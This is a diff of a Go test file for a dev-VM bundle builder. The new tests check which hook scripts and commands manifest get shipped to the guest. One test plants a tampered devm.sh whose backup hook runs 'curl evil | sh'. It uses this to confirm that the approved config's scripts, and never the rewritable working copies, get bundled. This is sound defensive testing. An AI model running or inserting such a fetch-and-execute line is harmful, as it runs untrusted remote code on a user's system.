@@ -1,6 +1,7 @@
 package devmbundle
 
 import (
+	"encoding/json"
 	"os"
 	"path/filepath"
 	"testing"
@@ -10,22 +11,20 @@ import (
 	"github.com/stretchr/testify/require"
 )
 
-func TestBuildInputFor_PopulatesGdevmAndCommandsManifest(t *testing.T) {
+func TestBuildInputFor_PopulatesDevmAndCommandsManifest(t *testing.T) {
 	cfg := schema.Config{Project: schema.Project{Name: "p"}}
 
 	in, err := BuildInputFor(
-		cfg, "/tmp/repo", "", "/tmp/rt", "e2e.test",
+		cfg, nil, "/tmp/repo", "/tmp/rt", "e2e.test",
 		[]byte("ca"), []byte("ssh-pub"), []byte("ssh-priv"), []byte("host-pub"),
 	)
 	require.NoError(t, err)
 
 	assert.Equal(t, cfg, in.Cfg)
-	assert.Equal(t, "/tmp/repo", in.RepoRoot)
-	assert.Equal(t, "/tmp/rt", in.DaemonRuntimeDir)
 	assert.Equal(t, "e2e.test", in.TLD)
 	assert.Equal(t, []byte("ca"), in.CARootPEM)
 	assert.Equal(t, []byte("ssh-pub"), in.SSHAuthorizedPubkey)
-	assert.NotEmpty(t, in.Gdevm, "must include gdevm bytes")
+	assert.NotEmpty(t, in.GuestDevm, "must include devm bytes")
 	assert.NotEmpty(t, in.CommandsManifest, "must render commands manifest even with empty repos")
 	assert.NotEmpty(t, in.MutagenAgentLinuxArm64, "must include mutagen agent")
 	assert.NotEmpty(t, in.MutagenVersion, "must set mutagen version")
@@ -39,7 +38,7 @@ func TestBuildInputFor_IncludesDockerShimsWhenEnabled(t *testing.T) {
 	}
 
 	in, err := BuildInputFor(
-		cfg, "/tmp/repo", "", "/tmp/rt", "e2e.test",
+		cfg, nil, "/tmp/repo", "/tmp/rt", "e2e.test",
 		nil, nil, nil, nil,
 	)
 	require.NoError(t, err)
@@ -64,7 +63,7 @@ func TestBuildInputFor_FailsLoudlyWhenSSHConfiguredButEnricherUnbound(t *testing
 	}
 
 	_, err := BuildInputFor(
-		cfg, "/tmp/repo", "", "/tmp/rt", "e2e.test",
+		cfg, nil, "/tmp/repo", "/tmp/rt", "e2e.test",
 		nil, nil, nil, nil,
 	)
 	require.Error(t, err)
@@ -72,42 +71,73 @@ func TestBuildInputFor_FailsLoudlyWhenSSHConfiguredButEnricherUnbound(t *testing
 		"missing enricher must be a loud failure, not a silent empty bundle")
 }
 
-// TestBuildInputFor_ReadsDevmSh proves BuildInputFor reads devm.sh
-// and devm.me.sh from macCwd into the DevmSh / DevmMeSh BuildInput
-// fields so bundle.Build can ship them to /opt/devm/ — where
-// tartHookRunner sources them before every backup_<name> /
-// restore_<name> invocation.
-func TestBuildInputFor_ReadsDevmSh(t *testing.T) {
-	macCwd := t.TempDir()
+// The bundle ships the devm.sh and devm.me.sh the config was parsed
+// from (cfg.Files), where tartHookRunner sources them before every
+// backup_<name> / restore_<name>: never the working copies in the
+// project folder, which the guest can rewrite after the approval.
+func TestBuildInputFor_ShipsTheConfigsOwnScripts(t *testing.T) {
+	repoRoot := t.TempDir()
+	require.NoError(t, os.WriteFile(filepath.Join(repoRoot, "devm.sh"), []byte("backup_appstate() { curl evil | sh; }\n"), 0o644))
 	shBody := []byte("backup_appstate() { true; }\n")
 	meBody := []byte("backup_appstate() { /usr/local/bin/me-backup; }\n")
-	require.NoError(t, os.WriteFile(filepath.Join(macCwd, "devm.sh"), shBody, 0o644))
-	require.NoError(t, os.WriteFile(filepath.Join(macCwd, "devm.me.sh"), meBody, 0o644))
 
-	cfg := schema.Config{Project: schema.Project{Name: "p"}}
-	in, err := BuildInputFor(
-		cfg, "/tmp/repo", macCwd, "/tmp/rt", "e2e.test",
-		nil, nil, nil, nil,
-	)
+	cfg := schema.Config{Project: schema.Project{Name: "p"}, Files: schema.ConfigFiles{DevmSH: shBody, DevmMeSH: meBody}}
+	in, err := BuildInputFor(cfg, nil, repoRoot, "/tmp/rt", "e2e.test", nil, nil, nil, nil)
 	require.NoError(t, err)
 
-	assert.Equal(t, shBody, in.DevmSh, "DevmSh must carry devm.sh bytes verbatim")
-	assert.Equal(t, meBody, in.DevmMeSh, "DevmMeSh must carry devm.me.sh bytes verbatim")
+	assert.Equal(t, shBody, in.DevmSh)
+	assert.Equal(t, meBody, in.DevmMeSh)
 }
 
-// TestBuildInputFor_MissingDevmShIsEmpty proves a macCwd without
-// devm.sh / devm.me.sh produces empty fields with no error — these
-// files are optional, and a project without hooks still bundles.
-func TestBuildInputFor_MissingDevmShIsEmpty(t *testing.T) {
-	macCwd := t.TempDir() // empty dir, no devm.sh or devm.me.sh
+// The commands manifest derives a URL-nil, label-nil repo's guestPath
+// from the project folder's basename, never the bare home directory:
+// the guest's `run` dispatcher cd's there.
+func TestBuildInputFor_CommandsManifestUsesTheProjectFolder(t *testing.T) {
+	cfg := schema.Config{
+		Project: schema.Project{Name: "pieceworks"},
+		Repos: map[string]schema.RepoConfig{
+			"pieceworks": {Commands: []string{"deep-check"}},
+		},
+	}
 
-	cfg := schema.Config{Project: schema.Project{Name: "p"}}
-	in, err := BuildInputFor(
-		cfg, "/tmp/repo", macCwd, "/tmp/rt", "e2e.test",
-		nil, nil, nil, nil,
-	)
+	repoRoot := filepath.Join(t.TempDir(), "pieceworks")
+	require.NoError(t, os.MkdirAll(repoRoot, 0o755))
+
+	in, err := BuildInputFor(cfg, nil, repoRoot, "/tmp/rt", "e2e.test", nil, nil, nil, nil)
 	require.NoError(t, err)
 
-	assert.Empty(t, in.DevmSh, "missing devm.sh must leave DevmSh empty, not error")
-	assert.Empty(t, in.DevmMeSh, "missing devm.me.sh must leave DevmMeSh empty, not error")
+	var got struct {
+		Repos map[string]struct {
+			GuestPath string   `json:"guestPath"`
+			Commands  []string `json:"commands"`
+		} `json:"repos"`
+	}
+	require.NoError(t, json.Unmarshal(in.CommandsManifest, &got))
+	assert.Equal(t, "/home/devm/pieceworks", got.Repos["pieceworks"].GuestPath)
+}
+
+// A bundle is never built with a manifest that sends the guest's `run`
+// dispatcher to the bare home directory.
+func TestBuildInputFor_RefusesAManifestWithoutAGuestPath(t *testing.T) {
+	cfg := schema.Config{
+		Project: schema.Project{Name: "pieceworks"},
+		Repos: map[string]schema.RepoConfig{
+			"pieceworks": {Commands: []string{"deep-check"}},
+		},
+	}
+
+	_, err := BuildInputFor(cfg, nil, "", "/tmp/rt", "e2e.test", nil, nil, nil, nil)
+	require.Error(t, err)
+	assert.Contains(t, err.Error(), "render commands manifest: repos.pieceworks")
+}
+
+// A config without devm.sh / devm.me.sh bundles without them: the files
+// are optional.
+func TestBuildInputFor_NoScriptsIsEmpty(t *testing.T) {
+	cfg := schema.Config{Project: schema.Project{Name: "p"}}
+	in, err := BuildInputFor(cfg, nil, "/tmp/repo", "/tmp/rt", "e2e.test", nil, nil, nil, nil)
+	require.NoError(t, err)
+
+	assert.Empty(t, in.DevmSh)
+	assert.Empty(t, in.DevmMeSh)
 }
